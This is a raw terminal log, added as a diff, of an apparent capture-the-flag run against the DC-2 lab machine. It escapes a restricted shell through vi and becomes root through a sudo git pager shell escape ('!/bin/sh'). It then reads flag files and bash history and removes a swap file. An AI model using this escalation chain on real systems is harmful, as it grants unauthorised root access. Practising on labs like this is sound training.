@@ -1,0 +1,154 @@
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sun Nov 29 23:51:01 2026 from 10.0.2.3
+tom@DC-2:~$ vi
+[?1h=[1;50r[m[m[0m[H[J[2;1H[1m~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~[0m[17;92HVIM - Vi IMproved[19;93Hversion 7.4.576[20;89Hby Bram Moolenaar et al.[21;73HModified by pkg-vim-maintainers@lists.alioth.debian.org[22;79HVim is open source and freely distributable[24;89HSponsor Vim development![25;78Htype  :help sponsor[1m<Enter>[0m    for information[27;78Htype  :q[1m<Enter>[0m[15Cto exit[28;78Htype  :help[1m<Enter>[0m  or  [1m<F1>[0m  for on-line help[29;78Htype  :help version7[1m<Enter>[0m   for version info[31;86HRunning in Vi compatible mode[32;78Htype  :set nocp[1m<Enter>[0m[8Cfor Vim defaults[33;78Htype  :help cp-default[1m<Enter>[0m for info on this[1;1H[50;1H:set shell=/bin/bash[1;1H[50;1H[K[50;1H:shell[?1l>[50;1H
+tom@DC-2:~$ export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+tom@DC-2:~$ su jerry
+Password: 
+jerry@DC-2:/home/tom$ sudo /usr/bin/git -p help config
+[?1h=GIT-CONFIG(1)                                                                                Git Manual                                                                               GIT-CONFIG(1)[m
+[m
+[m
+[m
+NAME[m
+       git-config - Get and set repository or global options[m
+[m
+SYNOPSIS[m
+       git config [<file-option>] [type] [-z|--null] name [value [value_regex]][m
+       git config [<file-option>] [type] --add name value[m
+       git config [<file-option>] [type] --replace-all name value [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get name [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-all name [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-regexp name_regex [value_regex][m
+       git config [<file-option>] [type] [-z|--null] --get-urlmatch name URL[m
+       git config [<file-option>] --unset name [value_regex][m
+       git config [<file-option>] --unset-all name [value_regex][m
+       git config [<file-option>] --rename-section old_name new_name[m
+       git config [<file-option>] --remove-section name[m
+       git config [<file-option>] [-z|--null] -l | --list[m
+       git config [<file-option>] --get-color name [default][m
+       git config [<file-option>] --get-colorbool name [stdout-is-tty][m
+       git config [<file-option>] -e | --edit[m
+[m
+[m
+DESCRIPTION[m
+       You can query/set/replace/unset options with this command. The name is actually the section and the key separated by a dot, and the value will be escaped.[m
+[m
+       Multiple lines can be added to an option by using the --add option. If you want to update or unset an option which can occur on multiple lines, a POSIX regexp value_regex needs to be[m
+       given. Only the existing values that match the regexp are updated or unset. If you want to handle the lines that do not match the regex, just prepend a single exclamation mark in front[m
+       (see also the section called “EXAMPLES”).[m
+[m
+       The type specifier can be either --int or --bool, to make git config ensure that the variable(s) are of the given type and convert the value to the canonical form (simple decimal number[m
+       for int, a "true" or "false" string for bool), or --path, which does some path expansion (see --path below). If no type specifier is passed, no checks or transformations are performed on[m
+       the value.[m
+[m
+       When reading, the values are read from the system, global and repository local configuration files by default, and options --system, --global, --local and --file <filename> can be used to[m
+       tell the command to read from only that location (see the section called “FILES”).[m
+[m
+       When writing, the new value is written to the repository local configuration file by default, and options --system, --global, --file <filename> can be used to tell the command to write to[m
+       that location (you can say --local but that is the default).[m
+[m
+       This command will fail with non-zero status upon error. Some exit codes are:[m
+[m
+        1. The config file is invalid (ret=3),[m
+[m
+        2. can not write to the config file (ret=4),[m
+[m
+        3. no section or name was provided (ret=2),[m
+:[K[K![K//[Kbb[Kii[Knn[K//[Kss[Khh[K[K!/bin/sh
+[?1l># cat /home/jerry/flag4.txt
+Good to see that you've made it this far - but you're not home yet. 
+
+You still need to get the final flag (the only flag that really counts!!!).  
+
+No hints here - you're on your own now.  :-)
+
+Go on - git outta here!!!!
+
+# cat /home/jerry/.bash_history
+cd 
+rm .bash_history
+exit
+cd 
+pwd
+ls
+id
+pwd
+vi flag4.txt
+ls
+sudo git
+sudo git help
+sudo git help status
+exit
+echo JERRY_OK; id; echo SHELL=$SHELL; echo PATH=$PATH; sudo -l
+exit
+sudo -l
+sudo /usr/bin/git -p help config
+sudo -l
+sudo /usr/bin/git -p help config
+# rm -f /home/tom/.swp; ls -la /home/tom
+total 40
+drwxr-x--- 3 tom  tom  4096 Nov 29 23:52 .
+drwxr-xr-x 4 root root 4096 Mar 21  2019 ..
+-rwxr-x--- 1 tom  tom   635 Nov 29 23:51 .bash_history
+-rwxr-x--- 1 tom  tom    30 Mar 21  2019 .bash_login
+-rwxr-x--- 1 tom  tom    30 Mar 21  2019 .bash_logout
+-rwxr-x--- 1 tom  tom    30 Mar 21  2019 .bash_profile
+-rwxr-x--- 1 tom  tom    30 Mar 21  2019 .bashrc
+-rwxr-x--- 1 tom  tom    95 Mar 21  2019 flag3.txt
+-rwxr-x--- 1 tom  tom    30 Mar 21  2019 .profile
+drwxr-x--- 3 tom  tom  4096 Mar 21  2019 usr
+# 
